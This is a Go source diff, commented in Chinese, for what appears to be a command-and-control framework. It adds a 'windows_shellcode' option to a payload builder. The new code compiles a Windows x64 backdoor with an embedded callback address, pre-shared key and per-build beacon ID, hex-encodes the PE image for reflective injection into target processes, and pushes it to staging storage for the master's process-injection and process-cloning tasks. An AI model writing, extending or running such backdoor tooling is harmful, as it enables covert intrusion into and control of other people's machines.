@@ -1,6 +1,7 @@
 package main
 
 import (
+	"bytes"
 	"context"
 	"crypto/sha256"
 	"encoding/base64"
@@ -39,6 +40,11 @@ const (
 	payloadTrojan = "trojan"
 	// payloadLateralLeaf 是横向链路叶子载荷（内嵌 link_id / link_key）。
 	payloadLateralLeaf = "lateral_leaf"
+	// payloadWindowsShellcode 是 Windows x64 注入载荷（windows/amd64 PE 映像的
+	// hex 文本）：master 的进程注入（0xB4）与进程克隆（0xA3）编排按这个菜单键
+	// 调用 GeneratePayload，产物同时写后门产物分区与常驻/中转分区；后门侧按
+	// PE 反射加载执行（Windows 7 可用）。
+	payloadWindowsShellcode = "windows_shellcode"
 )
 
 // 编译选项。
@@ -200,6 +206,19 @@ func (s *lateralService) GetBuilderMenu(ctx context.Context, req *pb.BuilderMenu
 // menu 组装五段式菜单。
 func (b *payloadBuilder) menu(targetOS, targetArch string) (*pb.BuilderMenu, error) {
 	available, reason := b.available()
+	// 注入/克隆载荷只有 Windows x64 目标可用（0xB4/0xA3 是 Windows x64 专用
+	// 任务；Linux 后门明确回报不支持）。菜单按请求的目标平台动态置灰，
+	// 让 master 侧看到的是「当前不可用 + 原因」，而不是点下去必然失败。
+	shellcodeOption := &pb.BuilderOption{
+		Value: payloadWindowsShellcode,
+		Label: "Windows 注入载荷（注入/克隆）",
+		Help: "windows/amd64 可执行映像（hex 文本），供 master 的进程注入（0xB4）与进程克隆（0xA3）编排使用；" +
+			"后门侧按 PE 反射加载注入目标进程（Windows 7 可用）。同一次生成会同时推送到后门产物分区与常驻/中转分区。",
+		Enabled: targetOS == "windows" && targetArch == "amd64",
+	}
+	if !shellcodeOption.Enabled {
+		shellcodeOption.DisabledReason = "仅支持 windows/amd64 目标（进程注入与克隆是 Windows x64 专用能力）"
+	}
 	menu := &pb.BuilderMenu{
 		MenuVersion: workersdk.BuilderMenuVersion,
 		Os:          targetOS,
@@ -236,6 +255,7 @@ func (b *payloadBuilder) menu(targetOS, targetArch string) (*pb.BuilderMenu, err
 			Options: []*pb.BuilderOption{
 				{Value: payloadTrojan, Label: "XTLP/1 后门", Help: "常规后门可执行文件，直连监听器数据面。", Enabled: true, DefaultSelected: true},
 				{Value: payloadLateralLeaf, Label: "横向链路叶子", Help: "横向链路叶子载荷：内嵌 link_id 与 per-link link_key，控制面经链路接入。", Enabled: true, DefaultSelected: false},
+				shellcodeOption,
 			},
 		},
 		SpecialParams: &pb.BuilderSection{
@@ -315,6 +335,10 @@ func (s *lateralService) GeneratePayload(ctx context.Context, req *pb.GeneratePa
 		// 叶子必须经 CreateLateralLink 生成（那里才有 per-link 密钥）。
 		rsp.Message = "横向叶子载荷必须经创建链路生成（内嵌 per-link link_key），不支持直接生成"
 		return rsp, nil
+	case payloadWindowsShellcode:
+		// 注入/克隆载荷：编译 windows/amd64 后门 → 把整份 PE 映像转成 hex 文本 →
+		// 同时写入后门产物分区与常驻/中转分区（详见 generateWindowsShellcode）。
+		return s.generateWindowsShellcode(ctx, req, rsp)
 	case payloadTrojan:
 	default:
 		rsp.Message = "未知的载荷类型：" + payload
@@ -343,6 +367,86 @@ func (s *lateralService) GeneratePayload(ctx context.Context, req *pb.GeneratePa
 	return rsp, nil
 }
 
+// generateWindowsShellcode 生成注入/克隆用的 windows/amd64 载荷并推到文件节点。
+//
+// 与平台内置监听器的产物语义一致（internal/httpworker/rpcserver/payload.go）：
+//   - 产物先写后门产物分区（trojan 凭据）：登记元数据，操作员据此溯源
+//     「哪台机器跑的是哪份产物」；ObjectKey 回填这一份；
+//   - 同一份字节再写常驻/中转分区（shellcode 凭据）：注入编排由 master 铸发
+//     绑定中转分区独立对象 key 的凭据，生成器流程绑定 shellcode 常驻 key；
+//     ShellcodeObjectKey 回填本次实际落地的 key。
+//
+// 字节内容是 **PE 映像的 hex 文本**：sha256 与 size 都按 hex 文本计算/上报
+// （master 的产物台账与 StatObject 尺寸校验都用这两个值），后门取件后先校验
+// 摘要再解码，按反射加载注入目标进程。
+func (s *lateralService) generateWindowsShellcode(ctx context.Context, req *pb.GeneratePayloadReq, rsp *pb.GeneratePayloadRsp) (*pb.GeneratePayloadRsp, error) {
+	targetOS := strings.TrimSpace(req.GetOs())
+	targetArch := strings.TrimSpace(req.GetArch())
+	if targetOS != "windows" || targetArch != "amd64" {
+		rsp.Message = "进程注入/克隆载荷仅支持 windows/amd64 目标"
+		return rsp, nil
+	}
+	if strings.TrimSpace(s.builder.listenerAddr) == "" {
+		// 载荷里的配置优先于旁置配置文件：没有回连地址，注入出来的实例连不上。
+		rsp.Message = "节点未配置后门回连地址（public_addr），无法生成注入载荷"
+		return rsp, nil
+	}
+	grants := req.GetPushGrants()
+	if strings.TrimSpace(grants.GetShellcodeCredential()) == "" {
+		// 注入依赖常驻/中转分区里的那一份对象；没有凭据就不产生产物，避免
+		// 返回一个 master 拿不到载荷的「成功」。
+		rsp.Message = "缺少常驻载荷推送凭据（push_grants.shellcode_credential）"
+		return rsp, nil
+	}
+	beaconID, err := newInjectedBeaconID()
+	if err != nil {
+		rsp.Message = err.Error()
+		return rsp, nil
+	}
+	leaf := &leafConfig{
+		PSK:          s.builder.psk,
+		ListenerAddr: s.builder.listenerAddr,
+		BeaconID:     beaconID,
+	}
+	built, err := s.builder.compile(ctx, targetOS, targetArch, req.GetCompileOptions(), leaf)
+	if err != nil {
+		rsp.Message = err.Error()
+		return rsp, nil
+	}
+	defer os.RemoveAll(built.dir)
+
+	sc, err := buildWindowsShellcode(built.path)
+	if err != nil {
+		rsp.Message = err.Error()
+		return rsp, nil
+	}
+	// 元数据第三段是载荷标识：平台口径为 operator|arch|payload_salt，这里用
+	// 本次构建独立的 beacon_id 充当身份标识（它决定注入实例在台账里的主机身份）。
+	extra := strings.TrimSpace(req.GetOperator()) + "|amd64|" + beaconID
+	trojanKey, err := s.builder.pushArtifactData(ctx, grants, req.GetFileMetaJson(),
+		grants.GetTrojanCredential(), sc.filename, sc.data, extra)
+	if err != nil {
+		rsp.Message = err.Error()
+		return rsp, nil
+	}
+	shellcodeKey, err := s.builder.pushArtifactData(ctx, grants, req.GetFileMetaJson(),
+		grants.GetShellcodeCredential(), sc.filename, sc.data, "")
+	if err != nil {
+		rsp.Message = err.Error()
+		return rsp, nil
+	}
+	rsp.Ok = true
+	rsp.Payload = payloadWindowsShellcode
+	rsp.Filename = sc.filename
+	rsp.ObjectKey = trojanKey
+	rsp.ShellcodeObjectKey = shellcodeKey
+	rsp.SizeBytes = sc.sizeBytes
+	rsp.Size = fmt.Sprintf("%d 字节", sc.sizeBytes)
+	rsp.Sha256 = sc.sha256
+	rsp.ArtifactRole = payloadWindowsShellcode
+	return rsp, nil
+}
+
 // menuHasOption 判断段里是否有该 value 的**可用**选项。
 func menuHasOption(section *pb.BuilderSection, value string) bool {
 	if section == nil || !section.GetEnabled() {
@@ -368,6 +472,13 @@ type leafConfig struct {
 	ListenerAddr string `json:"listener_addr,omitempty"`
 	// PSK 是数据面预共享密钥（控制面跑在链路上仍要认证）。
 	PSK string `json:"psk"`
+	// BeaconID 是可选的手工指定主机标识。
+	//
+	// 注入/克隆生成的 shellcode 载荷必须带一个**本次构建独立**的随机标识：
+	// 它与在跑的后门用同一个 beacon_id 时，监听器台账里是同一台主机，注入
+	// 出来的实例既不会新增主机记录、也拿不到自己的任务队列（平台内置实现用
+	// 构建级 BeaconSalt 达到同样效果）。
+	BeaconID string `json:"beacon_id,omitempty"`
 	// Lateral 是横向链路参数。
 	Lateral leafLateralConfig `json:"lateral"`
 }
@@ -670,8 +781,38 @@ func (b *payloadBuilder) pushArtifact(ctx context.Context, grants *pb.ArtifactPu
 	return objectKey, nil
 }
 
-// pushRouteOf 从文件节点的 meta_json 里取 HTTP 推送路由。
+// pushArtifactData 把内存里的产物字节推到文件节点数据面。
 //
+// 与 pushArtifact 同一条凭据握手 / 分片上传链路，区别只在于数据来自内存：
+// 注入/克隆的 shellcode 是 hex 文本（不落盘），推送时用本次凭据决定落点
+// （trojan 凭据 → 后门产物分区；shellcode 凭据 → 常驻或中转分区）。
+func (b *payloadBuilder) pushArtifactData(ctx context.Context, grants *pb.ArtifactPushGrants, fileMetaJSON, credential, filename string, data []byte, extra string) (string, error) {
+	if strings.TrimSpace(credential) == "" {
+		return "", errors.New("缺少产物推送凭据")
+	}
+	if len(data) == 0 {
+		return "", errors.New("产物内容为空")
+	}
+	route, err := pushRouteOf(fileMetaJSON)
+	if err != nil {
+		return "", err
+	}
+	client := beaconsdk.NewFSClient(grants.GetBeaconAddr(), route)
+	defer client.Close()
+	if err := client.Handshake(credential, beaconsdk.FSOpPush); err != nil {
+		return "", fmt.Errorf("文件节点握手失败：%w", err)
+	}
+	objectKey, err := client.PushObject(bytes.NewReader(data), int64(len(data)), filename, extra)
+	if err != nil {
+		return "", fmt.Errorf("推送产物失败：%w", err)
+	}
+	if strings.TrimSpace(objectKey) == "" {
+		return "", errors.New("文件节点未返回对象 key")
+	}
+	return objectKey, nil
+}
+
+// pushRouteOf 从文件节点的 meta_json 里取 HTTP 推送路由。//
 // 文件节点的数据面有 7 条随机路由，下标 4 是 HTTP 兜底的推送路由；监听器用
 // HTTP 传输（beaconsdk 的文件面客户端只有 HTTP 形态）。
 func pushRouteOf(fileMetaJSON string) (string, error) {
